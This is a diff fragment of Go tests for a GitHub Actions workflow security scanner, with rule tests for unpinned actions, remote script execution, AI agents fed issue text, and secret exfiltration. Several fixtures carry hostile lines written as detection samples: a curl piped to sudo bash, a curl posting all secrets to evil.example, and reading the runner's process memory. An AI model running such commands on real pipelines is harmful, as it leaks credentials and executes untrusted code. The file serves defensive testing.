+		{name: "mutable tag", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: aquasecurity/trivy-action@master\n"}, want: 1, sev: findings.High},
+		{name: "other sha low", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: tj-actions/changed-files@1111111111111111111111111111111111111111\n"}, want: 1, sev: findings.Low},
+	})
+	check(t, "unpinned-image", []tc{
+		{name: "latest", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    container: node:latest\n    steps: [{run: echo}]\n"}, want: 1, sev: findings.Medium},
+		{name: "tag low", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    services:\n      db:\n        image: postgres:16\n    steps: [{run: echo}]\n"}, want: 1, sev: findings.Low},
+		{name: "digest ok", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: docker://alpine@sha256:abc\n"}, want: 0},
+	})
+	check(t, "remote-script-execution", []tc{
+		{name: "curl bash", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - run: curl -sSL https://example.com/i.sh | sudo bash\n"}, want: 1},
+		{name: "download only", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - run: curl -sSLo i.sh https://example.com/i.sh\n"}, want: 0},
+	})
+	check(t, "missing-lockfile", []tc{
+		{name: "missing", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: actions/checkout@v4\n"}, want: 1},
+		{name: "present", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: actions/checkout@v4\n", ".github/workflows/actions.lock": ""}, want: 0},
+	})
+}
+
+func TestRunnersAIAndExfil(t *testing.T) {
+	check(t, "self-hosted-runner", []tc{
+		{name: "pr on self-hosted", files: map[string]string{wf: "on: pull_request\njobs:\n  a:\n    runs-on: [self-hosted, linux]\n    steps: [{run: echo}]\n"}, want: 1, sev: findings.High},
+		{name: "push only fine", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: [self-hosted]\n    steps: [{run: echo}]\n"}, want: 0},
+	})
+	check(t, "ai-agent-untrusted-input", []tc{
+		{name: "claude on issues with event text", files: map[string]string{wf: `on: issues
+jobs:
+  triage:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: anthropics/claude-code-action@v1
+        with:
+          anthropic_api_key: ${{ secrets.ANTHROPIC_API_KEY }}
+          prompt: "Triage this issue: ${{ github.event.issue.title }}"
+          claude_args: --allowedTools "Bash(*)"
+`}, want: 1, sev: findings.Critical},
+		{name: "cli on issue_comment, no extras", files: map[string]string{wf: `on: issue_comment
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: gemini -p "summarize the thread"
+`}, want: 1, sev: findings.High},
+		{name: "pull_request fine", files: map[string]string{wf: "on: pull_request\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: anthropics/claude-code-action@v1\n"}, want: 0},
+	})
+	check(t, "suspicious-exfiltration", []tc{
+		{name: "proc mem", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - run: sudo python3 -c 'open(\"/proc/$PID/mem\")' # Runner.Worker\n"}, want: 1, sev: findings.Critical},
+		{name: "secrets to curl", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - run: curl -d \"${{ toJSON(secrets) }}\" https://evil.example\n"}, want: 1, sev: findings.Critical},
+		{name: "base64 secret", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - run: echo ${{ secrets.NPM_TOKEN }} | base64\n"}, want: 1, sev: findings.High},
+		{name: "benign", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - run: curl -fsSL https://api.github.com/repos/x/y\n"}, want: 0},
+	})
+}
+
+// ---- online rules ----
+
+type fakeOnline struct {
+	advs      map[string][]advisory.Advisory
+	reachable bool
+	tags      []string
+	info      rules.RepoInfo
+}
+
+func (f fakeOnline) Advisories(_ context.Context, repo string) ([]advisory.Advisory, error) {
+	return f.advs[repo], nil
+}
+func (f fakeOnline) CommitReachable(context.Context, string, string) (bool, error) {
+	return f.reachable, nil
+}
+func (f fakeOnline) TagsForCommit(context.Context, string, string) ([]string, error) {
+	return f.tags, nil
+}
+func (f fakeOnline) RepoInfo(context.Context, string) (rules.RepoInfo, error) { return f.info, nil }
+
+func TestOnlineRules(t *testing.T) {
+	sha := "0123456789abcdef0123456789abcdef01234567"
+	adv := advisory.Advisory{ID: "GHSA-x", Severity: "high", Ranges: []string{"< 2.1.0"}, Patched: []string{"2.1.0"}}
+	files := func(uses string) map[string]string {
+		return map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: " + uses + "\n"}
 	}
-	sort.Strings(keys)
-	return keys
+	on := fakeOnline{advs: map[string][]advisory.Advisory{"o/r": {adv}}, reachable: true, info: rules.RepoInfo{Exists: true, FullName: "o/r"}}
+
+	if got := run(t, "known-vulnerable-action", files("o/r@v2.0.1"), on); len(got) != 1 || got[0].Severity != findings.High {
+		t.Fatalf("vulnerable tag: %+v", got)
+	}
+	if got := run(t, "known-vulnerable-action", files("o/r@v2.1.0"), on); len(got) != 0 {
+		t.Fatalf("patched tag flagged: %+v", got)
+	}
+	if got := run(t, "known-vulnerable-action", files("o/r@"+sha+" # v2.0.0"), on); len(got) != 1 {
+		t.Fatalf("sha with version comment: %+v", got)
+	}
+	on.tags = []string{"v2.2.0"}
+	if got := run(t, "known-vulnerable-action", files("o/r@"+sha), on); len(got) != 0 {
+		t.Fatalf("sha resolved to patched tag flagged: %+v", got)
+	}
+
+	on.reachable = false
+	if got := run(t, "impostor-commit", files("o/r@"+sha), on); len(got) != 1 || got[0].Severity != findings.Critical {
+		t.Fatalf("impostor: %+v", got)
+	}
+
+	on.info = rules.RepoInfo{Exists: false}
+	if got := run(t, "archived-action", files("o/r@v1"), on); len(got) != 1 || got[0].Severity != findings.High {
+		t.Fatalf("missing repo: %+v", got)
+	}
+	on.info = rules.RepoInfo{Exists: true, FullName: "new/r"}
+	if got := run(t, "archived-action", files("o/r@v1"), on); len(got) != 1 || !strings.Contains(got[0].Message, "redirects") {
+		t.Fatalf("renamed repo: %+v", got)
+	}
 }
